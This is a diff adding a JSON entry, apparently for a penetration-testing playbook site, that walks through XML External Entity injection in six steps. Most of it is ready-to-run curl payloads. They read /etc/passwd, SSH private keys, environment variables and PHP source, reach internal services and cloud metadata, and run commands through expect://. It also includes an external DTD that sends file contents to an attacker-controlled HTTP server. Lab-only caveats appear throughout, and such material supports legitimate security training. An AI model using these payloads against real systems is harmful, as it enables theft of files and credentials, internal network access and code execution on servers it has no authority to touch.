@@ -1,0 +1,377 @@
+{
+ "slug": "xxe",
+ "title": "XXE — XML External Entity Injection",
+ "navTitle": "",
+ "icon": "📜",
+ "sector": "web",
+ "group": "web",
+ "groupLabel": "Web Attacks",
+ "kind": "web",
+ "order": 80,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "xxe"
+ ],
+ "description": "XXE is an XML parser doing what it was told: resolving an external entity. When the application accepts XML and the parser allows `SYSTEM`, you can read local files, make the server fetch internal URLs, or push data out through a DTD you host. The parser config decides everything — the payload just proves which behaviour is enabled.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "xxe-detect-xxe",
+   "title": "Detect XXE",
+   "rawTitle": "Detect XXE",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "xxe-01",
+     "n": "01",
+     "title": "Confirm entity expansion",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY test \"ENTITY_PING\">]><root>&test;</root>'\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY test \"ENTITY_PING\">]><root><name>&test;</name></root>'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`ENTITY_PING` in the response where the entity was referenced.",
+      "decision": "the entity expands → Step 02. The value is rejected or stripped → the parser disabled entities; try an `XInclude` payload or move on.",
+      "next": "Step 02.",
+      "mistake": "sending XML to a JSON endpoint without changing `Content-Type`. Many frameworks only route to the XML parser when the header says XML.",
+      "evidence": "the request, the content type, and the expanded value."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "xxe",
+     "tags": [
+      "xxe"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "xxe-exploit",
+   "title": "Exploit",
+   "rawTitle": "Exploit",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "xxe-02",
+     "n": "02",
+     "title": "Read a local file",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><root>&xxe;</root>'\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///C:/Windows/win.ini\">]><root>&xxe;</root>'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`root:x:0:0` or Windows INI content inside the response.",
+      "decision": "the file reads → Step 03 for source and secrets. The response is empty or errors → the entity is resolved but not reflected; Step 04 for out-of-band.",
+      "next": "Step 03 or Step 04.",
+      "mistake": "assuming `/etc/passwd` is the goal. It is the proof; the value is in application configs, keys, and cloud metadata.",
+      "evidence": "the file path and the returned content."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "xxe",
+     "tags": [
+      "xxe"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "xxe-03",
+     "n": "03",
+     "title": "Read source and configuration",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=<FILE>\">]><root>&xxe;</root>' | grep -oE '[A-Za-z0-9+/=]{40,}' | base64 -d\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///home/<USERNAME>/.ssh/id_rsa\">]><root>&xxe;</root>'\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///proc/self/environ\">]><root>&xxe;</root>'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "base64 that decodes to PHP or config source, private keys, and environment variables with credentials.",
+      "decision": "source reads → look for database credentials and new endpoints. A key reads → use it. Nothing readable → Step 04 for blind exfiltration.",
+      "next": "Step 04 or credential reuse.",
+      "mistake": "reading a PHP file without the base64 filter. Raw `<?php` breaks the XML parse; the filter encodes it first.",
+      "evidence": "the file path, the decoded source, and the secret found (redacted)."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "xxe",
+     "tags": [
+      "xxe"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "xxe-04",
+     "n": "04",
+     "title": "Exfiltrate blind with an external DTD",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "cat > evil.dtd <<'EOF'\n<!ENTITY % file SYSTEM \"file:///etc/passwd\">\n<!ENTITY % eval \"<!ENTITY &#x25; exfil SYSTEM 'http://<ATTACKER_IP>/?x=%file;'>\">\n%eval;\n%exfil;\nEOF\npython3 -m http.server 80"
+      },
+      {
+       "lang": "bash",
+       "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY % ext SYSTEM \"http://<ATTACKER_IP>/evil.dtd\"> %ext;]><root>test</root>'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "the target can reach your HTTP server. This sends target file content to your host; use an authorised lab only.",
+      "lookFor": "a request in your HTTP log whose query string contains the file contents.",
+      "decision": "the callback carries data → exfiltrate the files you need and stop. A callback arrives with no data → the parser blocks parameter entities; use an error-based DTD or Step 05.",
+      "next": "evidence capture.",
+      "mistake": "putting the file entity directly in the request body when the response is not reflected. Blind XXE needs an external DTD and a parameter entity.",
+      "evidence": "the DTD, the callback URL, and the exfiltrated content."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "xxe",
+     "tags": [
+      "xxe"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "xxe-05",
+     "n": "05",
+     "title": "Turn XXE into SSRF",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"http://127.0.0.1:8080/\">]><root>&xxe;</root>'\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/\">]><root>&xxe;</root>'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "an internal service response, a cloud metadata document, or a different error for open vs closed ports.",
+      "decision": "internal content returns → enumerate the internal service. Errors differ by port → blind port scan through the parser.",
+      "next": "the internal service page or cloud credential abuse.",
+      "mistake": "using only `file://`. `http://`, `https://`, and `ftp://` turn XXE into SSRF and often reach further than the filesystem.",
+      "evidence": "the internal URL, the response, and the reachable service."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "xxe",
+     "tags": [
+      "xxe"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "xxe-06",
+     "n": "06",
+     "title": "Try code execution",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"expect://id\">]><root>&xxe;</root>'\ncurl -sS -X POST \"http://<TARGET_IP>/<PATH>\" -H \"Content-Type: application/xml\" -d '<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"expect://cat${IFS}/etc/passwd\">]><root>&xxe;</root>'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "the `expect` PHP extension is loaded and `expect://` is allowed. This executes commands on the target; lab use only.",
+      "lookFor": "`uid=` in the response.",
+      "decision": "execution works → capture proof and stop. `expect://` is unsupported → XXE remains a file-read/SSRF finding; report that impact.",
+      "next": "local enumeration from the web user.",
+      "mistake": "assuming `expect` is installed. It is not part of a default PHP build; check `phpinfo()` or the module list first.",
+      "evidence": "the payload and the command output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "xxe",
+     "tags": [
+      "xxe"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "xxe-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "Entity expands",
+       "Read a file (Step 02)",
+       "Stop at `ENTITY_PING`"
+      ],
+      [
+       "Response reflects file",
+       "Read source and keys (Step 03)",
+       "Only read `/etc/passwd`"
+      ],
+      [
+       "No reflection",
+       "Blind DTD (Step 04)",
+       "Keep sending direct entities"
+      ],
+      [
+       "`file://` blocked",
+       "Try `http://` (Step 05)",
+       "Assume XXE is dead"
+      ],
+      [
+       "Internal HTTP responds",
+       "Enumerate it (Step 05)",
+       "Treat it as a web bug only"
+      ],
+      [
+       "`expect://` works",
+       "Prove `id` and stop (Step 06)",
+       "Run destructive commands"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "xxe-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "Payload rejected as invalid XML",
+       "Unescaped characters",
+       "Base64 the file through `php://filter`"
+      ],
+      [
+       "Entity shows literally",
+       "Entities disabled",
+       "Try `XInclude` or a different endpoint"
+      ],
+      [
+       "No response change",
+       "Blind parser",
+       "Use an external DTD callback"
+      ],
+      [
+       "`Content-Type` error",
+       "Endpoint expects JSON",
+       "Send both `application/xml` and a JSON body"
+      ],
+      [
+       "Callback never arrives",
+       "Egress filtered",
+       "Try an internal URL or another protocol"
+      ],
+      [
+       "`expect://` fails",
+       "Module not loaded",
+       "Report file read instead"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "xxe-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The XML endpoint and the content type accepted.",
+      "The entity that expanded and the parser behaviour (file, SSRF, blind).",
+      "Every file read or internal URL reached.",
+      "The callback URL and exfiltrated data for blind XXE.",
+      "Any command execution output."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "xxe-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`man curl`, `man python3`.",
+      "OWASP XXE prevention:",
+      "PortSwigger XXE:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "xxe-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl` and `python3`. No target was contacted, so every step is **Documented**. Parser configuration, egress, and the `expect` extension are environment dependent; Steps 04–06 are **Conditional** or **Advanced** and can move data out of the target."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 6,
+ "commandCount": 7
+}
